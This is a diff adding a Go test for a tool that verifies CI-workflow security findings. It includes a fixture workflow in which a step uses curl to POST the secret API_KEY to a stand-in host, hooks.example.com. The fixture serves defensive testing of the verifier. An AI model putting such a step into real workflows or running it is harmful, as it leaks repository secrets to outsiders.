@@ -410,3 +410,40 @@ func TestVerifyMinimizeKeepsJobIf(t *testing.T) {
 		t.Fatalf("job if: gate was bypassed — false positive (%s)", r.Detail)
 	}
 }
+
+// secret-exfiltration: a secret sent to a named destination. The gate stands up
+// a local sink, points the destination at it, and proves the canary secret
+// arrives (control uses a different value).
+const exfilVulnWF = `name: ci
+on: [push]
+jobs:
+  leak:
+    runs-on: ubuntu-latest
+    steps:
+      - run: curl -s -X POST https://hooks.example.com/collect -d "token=${{ secrets.API_KEY }}"
+`
+
+func TestVerifySecretExfil(t *testing.T) {
+	if _, err := exec.LookPath("act"); err != nil {
+		t.Skip("act not on PATH")
+	}
+	dir := t.TempDir()
+	wfDir := filepath.Join(dir, ".github", "workflows")
+	if err := os.MkdirAll(wfDir, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	wf := filepath.Join(wfDir, "ci.yml")
+	mustWrite(t, wf, exfilVulnWF)
+	ctx, cancel := context.WithTimeout(context.Background(), 5*time.Minute)
+	defer cancel()
+	r, err := Verify(ctx, Candidate{
+		WorkflowPath: wf, Event: "push", Class: "secret-exfiltration",
+		Job: "leak", SinkLine: 7, Secret: "API_KEY", Destination: "hooks.example.com",
+	}, Options{})
+	if err != nil {
+		t.Skipf("runtime unavailable: %v", err)
+	}
+	if r.Outcome != Verified || r.ControlFerd {
+		t.Fatalf("outcome=%s control=%v (%s); secret should leak to the sink", r.Outcome, r.ControlFerd, r.Detail)
+	}
+}
